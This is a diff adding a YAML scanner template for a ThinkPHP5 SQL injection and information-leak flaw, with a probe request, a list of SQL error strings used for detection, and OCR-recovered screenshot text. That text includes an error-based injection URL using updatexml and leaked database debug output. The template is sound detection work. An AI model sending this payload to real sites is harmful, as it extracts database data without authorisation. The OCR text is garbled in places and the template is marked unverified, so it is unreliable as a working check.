@@ -1,0 +1,130 @@
+Id:
+VulnIde: 'vuln-Tss-20771'
+Name: 'ThinkPHP5 SQL注入漏洞 &amp;&amp; 敏感信息泄露'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/your-vps-ip/index.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ThinkPHP5 SQL注入漏洞 &amp;&amp; 敏感信息泄露
+  【文章关键词】ThinkPHP5 SQL注入漏洞 &amp;&amp; 敏感信息泄露
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743668455457109.png ---
+  不→
+  C(A不安全|http://your-vps-ip/index.php?ids[0,updatexml(0,concat(0xa,user0),0)]=1
+  ☆
+  [10501]PDoExceptioninConnection.phpline388
+  ro0t@192.168.64.3'
+  379.
+  $this->PDoStatement->execute();
+  380.
+  //调试结束
+  381.
+  $this->debug(false);
+  382.
+  //返回结果集
+  383.
+  return $this->getResult($pdo,$procedure);
+  384.
+  }catch（\PDoException $e）{
+  385.
+  if ($this->isBreak($e)）{
+  386.
+  return $this->close()->query($sql, $bind, $master, $pdo);
+  387.
+  388.
+  throw new PDoException($e, $this->config, $this->getLastsql());
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-48943）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=148943
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP5 SQL注入漏洞 &amp;&amp; 敏感信息泄露
+    Description: |
+      【语料描述】ThinkPHP5 SQL注入漏洞 &amp;&amp; 敏感信息泄露
+      【文章关键词】ThinkPHP5 SQL注入漏洞 &amp;&amp; 敏感信息泄露
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743668455457109.png ---
+      不→
+      C(A不安全|http://your-vps-ip/index.php?ids[0,updatexml(0,concat(0xa,user0),0)]=1
+      ☆
+      [10501]PDoExceptioninConnection.phpline388
+      ro0t@192.168.64.3'
+      379.
+      $this->PDoStatement->execute();
+      380.
+      //调试结束
+      381.
+      $this->debug(false);
+      382.
+      //返回结果集
+      383.
+      return $this->getResult($pdo,$procedure);
+      384.
+      }catch（\PDoException $e）{
+      385.
+      if ($this->isBreak($e)）{
+      386.
+      return $this->close()->query($sql, $bind, $master, $pdo);
+      387.
+      388.
+      throw new PDoException($e, $this->config, $this->getLastsql());
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-48943）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-48943, OCR)
+    Description: |
+      [Corpus-OCR] SQL Injection (xsssql aid-48943). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
